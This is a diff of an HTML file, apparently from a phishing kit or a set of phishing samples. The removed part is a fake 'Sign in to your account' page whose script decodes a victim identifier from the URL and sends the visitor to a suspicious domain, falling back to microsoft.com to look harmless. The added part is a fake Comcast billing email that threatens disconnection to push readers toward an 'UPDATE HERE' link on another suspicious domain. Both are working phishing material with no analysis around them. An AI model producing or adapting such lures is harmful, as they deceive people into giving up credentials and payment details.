@@ -1,45 +1,18 @@
-<!DOCTYPE html>
-<html>
-   <head>
-      <meta charset="utf-8">
-      <meta http-equiv="X-UA-Compatible" content="IE=edge">
-      <title>Sign in to your account</title>
-      <meta name="viewport" content="width=device-width, initial-scale=1">
-   </head>
-   <body>
-      <script>
-         
-         function b64DecodeUnicode(str) {
-           // Going backwards: from bytestream, to percent-encoding, to original string.
-           return decodeURIComponent(atob(str).split('').map(function(c) {
-               return '%' + ('00' + c.charCodeAt(0).toString(16)).slice(-2);
-           }).join(''));
-         }
-         
-         function redirectPage(){
-           var query = window.location.href;
-           console.log(query);
-           var res = query.split("#");
-           var data1 = res[0];
-           var data2 = res[1];
-           console.log(data1);
-           console.log(data2);
-         
-           var id = b64DecodeUnicode(data2);
-           console.log(id);
-         
-           if (data2)
-           {
-             console.log("true");
-             window.location.href = "https://canor.cfd/bna"+"#"+id;
-           }else{
-             console.log("false");
-             window.location.href = "https://microsoft.com";
-           }
-         }
-         
-         redirectPage();
-         
-      </script>
-   </body>
-</html>
+<p>&nbsp;</p>
+<table cellspacing="0" cellpadding="0">
+<tbody>
+<tr>
+<td>
+<h1>Update your billing information is correct</h1>
+<p>we recently encountered an error on your billing,update your billing info to prevent disconnect.</p>
+<a href="https://morax.sbs/lifa/">UPDATE HERE</a><br />
+<p>Please take a moment to check your account billing information is correct. It's important to keep your billing information up to date to ensure you are not disconnected from our services</p>
+<div>
+<div>Sincerely, Billing@comcast</div>
+<div>&nbsp;</div>
+<div>This message was sent by an automated system. Please do not reply to this email</div>
+</div>
+</td>
+</tr>
+</tbody>
+</table>
